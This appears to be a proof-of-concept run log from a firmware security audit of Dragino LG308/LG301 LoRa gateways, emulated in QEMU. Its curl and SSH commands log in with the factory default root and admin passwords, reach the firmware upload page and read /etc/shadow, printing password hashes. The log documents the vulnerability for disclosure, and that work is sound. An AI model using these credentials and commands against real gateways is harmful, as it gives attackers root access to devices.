@@ -1,0 +1,140 @@
+# B04-08 PoC run. QEMU command (also in qemu.txt):
+/usr/bin/qemu-system-mips -name B04-08-poc -M malta -cpu 24Kf -m 256M -smp 1 -accel tcg -nodefaults -display
+#   none -monitor none -no-reboot -serial
+#   file:/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Dragino/LG308_LG301__B04-08/poc/logs/emu/run/console.log
+#   -serial
+#   file:/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Dragino/LG308_LG301__B04-08/poc/logs/emu/run/observer.log
+#   -kernel /home/tangzhizhuo/datasets/kernels/mipseb/vmlinux-4.19.0-21-4kc-malta -initrd
+#   /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Dragino/LG308_LG301__B04-08/_work/repro/emu/guest.cpio
+#   -append 'console=ttyS0,115200 rdinit=/lab/start rootfstype=ramfs loglevel=7 panic=0' -nic
+#   user,model=pcnet,restrict=on,ipv6=off,net=10.130.1.0/24,host=10.130.1.2,hostfwd=tcp:127.0.0.1:40147-10.130.1.1:80,hostfwd=tcp:127.0.0.1:59649-10.130.1.1:22
+#   -nic user,model=pcnet,restrict=on,ipv6=off,net=10.0.3.0/24 -pidfile
+#   /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Dragino/LG308_LG301__B04-08/_work/repro/emu/vm.pid
+# host 127.0.0.1:40147 -> guest 10.130.1.1:80 (uhttpd), 127.0.0.1:59649 -> guest 10.130.1.1:22 (dropbear)
+# 1) no credentials: the CGI area demands HTTP Basic authentication
+[2026-12-28T19:40:33Z] $ /usr/bin/curl -q --noproxy '*' --http1.1 -i -sS --connect-timeout 5 --max-time 180 -H 'Host: 10.130.1.1' -H \
+    'Connection: close' http://127.0.0.1:40147/cgi-bin/home.has
+HTTP/1.1 401 Authorization Required
+Connection: close
+Transfer-Encoding: chunked
+WWW-Authenticate: Basic realm="dragino-"
+Content-Type: text/plain
+
+Authorization Required
+[exit 0] (0.0s)
+# 2) factory default "root:dragino" (Authorization: Basic cm9vdDpkcmFnaW5v) on /cgi-bin/home.has
+[2026-12-28T19:40:33Z] $ /usr/bin/curl -q --noproxy '*' --http1.1 -i -sS --connect-timeout 5 --max-time 180 -H 'Host: 10.130.1.1' -H \
+    'Connection: close' -H 'Authorization: Basic cm9vdDpkcmFnaW5v' http://127.0.0.1:40147/cgi-bin/home.has
+HTTP/1.1 200 OK
+Connection: close
+Transfer-Encoding: chunked
+content-type: text/html
+
+
+
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+
+  <title>
+ LoRa Gateway</title>
+[... 474 more lines in 02-root-default-home.stdout]
+[... 3 body lines matching /LoRa Gateway</title>|Firmware Upgrade|logout\.has|Firmware: lgw/ ...]
+<a href="/cgi-bin/system-firmware.has">Firmware Upgrade</a>
+<a href="/cgi-bin/logout.has">Logout</a>
+<span>Firmware: lgw-5.4.1773647212</span>
+[exit 0] (4.3s)
+# 3) factory default "admin:dragino" (Basic YWRtaW46ZHJhZ2lubw==) on the firmware update page
+[2026-12-28T19:40:37Z] $ /usr/bin/curl -q --noproxy '*' --http1.1 -i -sS --connect-timeout 5 --max-time 180 -H 'Host: 10.130.1.1' -H \
+    'Connection: close' -H 'Authorization: Basic YWRtaW46ZHJhZ2lubw==' \
+    http://127.0.0.1:40147/cgi-bin/system-firmware.has
+HTTP/1.1 200 OK
+Connection: close
+Transfer-Encoding: chunked
+content-type: text/html
+
+
+[... 247 more lines in 03-admin-default-firmware.stdout]
+[... 6 body lines matching /<h2>Firmware Update|<form action=|type=file|VALUE="Upload"|Proceed with Flash|VALUE="Proceed"/ ...]
+<h2>Firmware Update</h2>
+<form action="/cgi-bin/system-firmware.has" method=POST enctype="multipart/form-data" >
+<td colspan="2"><input type=file name=uploadfile></td>
+<td colspan="2"><INPUT TYPE="SUBMIT" name="BUTTON" VALUE="Upload"></td>
+<td colspan="5"><h3> Proceed with Flash </h3></td>
+<INPUT TYPE="SUBMIT" name="BUTTON" VALUE="Proceed">
+[exit 0] (0.2s)
+# 4) same default session, form button "Upload" only (NOT "Proceed"): haserl CGI stages the uploaded file as
+#   /tmp/flash.bin in guest RAM (system-firmware.has:11)
+[2026-12-28T19:40:37Z] $ /usr/bin/curl -q --noproxy '*' --http1.1 -i -sS --connect-timeout 5 --max-time 180 -H 'Host: 10.130.1.1' -H \
+    'Connection: close' -H 'Authorization: Basic YWRtaW46ZHJhZ2lubw==' --form-string BUTTON=Upload -F \
+    'uploadfile=@poc-dummy-upload.bin;filename=poc-dummy-upload.bin' \
+    http://127.0.0.1:40147/cgi-bin/system-firmware.has
+HTTP/1.1 200 OK
+Connection: close
+Transfer-Encoding: chunked
+content-type: text/html
+
+
+<!DOCTYPE html>
+<html lang="en">
+[... 256 more lines in 04-admin-default-upload-dummy.stdout]
+[... 4 body lines matching /You uploaded a file named|bytes long|MD5 checksum|SHA256 checksum/ ...]
+You uploaded a file named <b>poc-dummy-upload.bin</b>
+bytes long.
+The MD5 checksum is: 95b712b4d53ec6b42a48025491d5ad41
+The SHA256 checksum is: 63d0959ce9c87e9765d325c65b092c8e998e15e268a601890a194762366a8b20
+[exit 0] (0.4s)
+# 5) control: wrong password for root (Basic cm9vdDpub3QtdGhlLXBhc3N3b3Jk)
+[2026-12-28T19:40:38Z] $ /usr/bin/curl -q --noproxy '*' --http1.1 -i -sS --connect-timeout 5 --max-time 180 -H 'Host: 10.130.1.1' -H \
+    'Connection: close' -H 'Authorization: Basic cm9vdDpub3QtdGhlLXBhc3N3b3Jk' \
+    http://127.0.0.1:40147/cgi-bin/home.has
+HTTP/1.1 401 Authorization Required
+Connection: close
+Transfer-Encoding: chunked
+WWW-Authenticate: Basic realm="dragino-"
+Content-Type: text/plain
+
+Authorization Required
+[exit 0] (0.0s)
+# 6) dropbear/SSH as root with the factory default password "dragino" (password supplied through SSH_ASKPASS)
+[2026-12-28T19:40:38Z] $ setsid -w /usr/bin/ssh -v -p 59649 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o \
+    GlobalKnownHostsFile=/dev/null -o PubkeyAuthentication=no -o HostKeyAlgorithms=+ssh-rsa -o \
+    PubkeyAcceptedAlgorithms=+ssh-rsa -o PreferredAuthentications=password,keyboard-interactive -o \
+    NumberOfPasswordPrompts=1 -o ConnectTimeout=30 root@127.0.0.1 'echo "--- id ---"; id; echo "--- \
+    /etc/shadow (live) ---"; head -2 /etc/shadow; echo "--- listening ---"; netstat -lntp 2>/dev/null | grep \
+    -E ":(22|80) "; echo "--- release ---"; grep -E "RELEASE|ARCH" /etc/openwrt_release; uname -r'
+--- id ---
+uid=0(root) gid=0(root)
+--- /etc/shadow (live) ---
+root:$1$MAkVl34c$9eLoDsXqKYYM.jO7wlCeO.:18344:0:99999:7:::
+admin:$1$LUZRGIy6$qVT4EevBLD6tqBeuT/D4P/:18344:0:99999:7:::
+--- listening ---
+tcp        0      0 0.0.0.0:80              0.0.0.0:*               LISTEN      1211/uhttpd
+tcp        0      0 0.0.0.0:22              0.0.0.0:*               LISTEN      1498/dropbear
+tcp        0      0 :::80                   :::*                    LISTEN      1211/uhttpd
+tcp        0      0 :::22                   :::*                    LISTEN      1498/dropbear
+--- release ---
+DISTRIB_RELEASE='18.06-SNAPSHOT'
+DISTRIB_ARCH='mips_24kc'
+4.19.0-21-4kc-malta
+[stderr] debug1: Connection established.
+[stderr] debug1: Remote protocol version 2.0, remote software version dropbear
+[stderr] debug1: Authenticating to 127.0.0.1:59649 as 'root'
+[stderr] debug1: Authentications that can continue: publickey,password
+[stderr] Authenticated to 127.0.0.1 ([127.0.0.1]:59649) using "password".
+[exit 0] (1.0s)
+# 7) control: dropbear as root with a wrong password
+[2026-12-28T19:40:39Z] $ setsid -w /usr/bin/ssh -v -p 59649 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o \
+    GlobalKnownHostsFile=/dev/null -o PubkeyAuthentication=no -o HostKeyAlgorithms=+ssh-rsa -o \
+    PubkeyAcceptedAlgorithms=+ssh-rsa -o PreferredAuthentications=password,keyboard-interactive -o \
+    NumberOfPasswordPrompts=1 -o ConnectTimeout=30 root@127.0.0.1 id
+
+[stderr] debug1: Connection established.
+[stderr] debug1: Remote protocol version 2.0, remote software version dropbear
+[stderr] debug1: Authenticating to 127.0.0.1:59649 as 'root'
+[stderr] debug1: Authentications that can continue: publickey,password
+[stderr] debug1: Authentications that can continue: publickey,password
+[stderr] root@127.0.0.1: Permission denied (publickey,password).
+[exit 255] (0.8s)
+# end of run: {"end_utc": "2026-12-28T19:40:43Z", "qemu_exitcode": 0, "elapsed_s": 66.9}
